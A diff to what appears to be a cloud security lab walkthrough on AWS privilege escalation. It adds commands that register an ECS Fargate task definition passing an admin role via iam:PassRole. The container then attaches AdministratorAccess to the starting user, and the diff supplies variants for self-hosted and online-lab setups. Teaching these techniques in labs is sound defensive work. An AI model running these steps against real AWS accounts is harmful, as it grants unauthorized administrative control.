@@ -129,6 +129,11 @@ echo "Public subnet: $SUBNET_ID"
 
 This is the core of the escalation. You use `iam:PassRole` to attach `pl-prod-sts001-ecs002-admin-role` as the task role. Any container in this task definition automatically receives temporary credentials for that role via the ECS credential provider endpoint at `169.254.170.2`. The container command directly calls `iam:AttachUserPolicy` using those admin credentials to grant `AdministratorAccess` to your starting user:
 
+> [!ONLINE]
+> **Online labs:** Containers in the online labs environment have no outbound internet access, so the public image in this step will not pull. Substitute the Lab Image value shown in your lab terminal (export it as `LAB_IMAGE`) for `amazon/aws-cli:latest` -- it already includes the AWS CLI.
+
+**Self-hosted (default):**
+
 ```bash
 ADMIN_ROLE_ARN="arn:aws:iam::${ACCOUNT_ID}:role/pl-prod-sts001-ecs002-admin-role"
 STARTING_USER="pl-prod-sts001-ecs002-starting-user"
@@ -146,6 +151,53 @@ TASK_DEF='{
     {
       "name": "escalation-container",
       "image": "amazon/aws-cli:latest",
+      "essential": true,
+      "command": [
+        "iam",
+        "attach-user-policy",
+        "--user-name",
+        "'$STARTING_USER'",
+        "--policy-arn",
+        "arn:aws:iam::aws:policy/AdministratorAccess"
+      ],
+      "logConfiguration": {
+        "logDriver": "awslogs",
+        "options": {
+          "awslogs-create-group": "true",
+          "awslogs-group": "/ecs/'$TASK_FAMILY'",
+          "awslogs-region": "'$AWS_REGION'",
+          "awslogs-stream-prefix": "ecs"
+        }
+      }
+    }
+  ]
+}'
+
+aws ecs register-task-definition \
+    --region $AWS_REGION \
+    --cli-input-json "$TASK_DEF"
+```
+
+**Online labs:**
+
+```bash
+LAB_IMAGE="<the Lab Image value shown in your lab terminal>"
+ADMIN_ROLE_ARN="arn:aws:iam::${ACCOUNT_ID}:role/pl-prod-sts001-ecs002-admin-role"
+STARTING_USER="pl-prod-sts001-ecs002-starting-user"
+TASK_FAMILY="pl-sts001-ecs002-admin-escalation"
+
+TASK_DEF='{
+  "family": "'$TASK_FAMILY'",
+  "networkMode": "awsvpc",
+  "requiresCompatibilities": ["FARGATE"],
+  "cpu": "256",
+  "memory": "512",
+  "taskRoleArn": "'$ADMIN_ROLE_ARN'",
+  "executionRoleArn": "'$ADMIN_ROLE_ARN'",
+  "containerDefinitions": [
+    {
+      "name": "escalation-container",
+      "image": '"$LAB_IMAGE"',
       "essential": true,
       "command": [
         "iam",
@@ -211,11 +263,6 @@ echo "Container exit code: $EXIT_CODE"
 # 0 = success; the admin policy was attached
 ```
 
-### Online Labs vs. Self-Hosted
-
-**Self-hosted (default):** the walkthrough above works exactly as written -- the Fargate task or Batch job pulls its container image straight from the public registry.
-
-**Online labs:** in the online labs environment, containers have no outbound internet access, so public registries such as Docker Hub are unreachable and the image pull fails. Use the pre-built private ECR image that ships with the online lab environment instead -- it already has the AWS CLI installed, so drop any `apk add` / `pip install` bootstrapping from the container command and run the same AWS CLI command directly.
 
 ## Verification
 
